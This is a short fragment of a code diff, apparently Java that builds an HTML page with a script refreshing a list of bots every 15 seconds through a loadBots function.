+        + "(async()=>{ await loadBots(); setInterval(loadBots,15000); })();"
+        + "</script></body></html>";
     }
 }
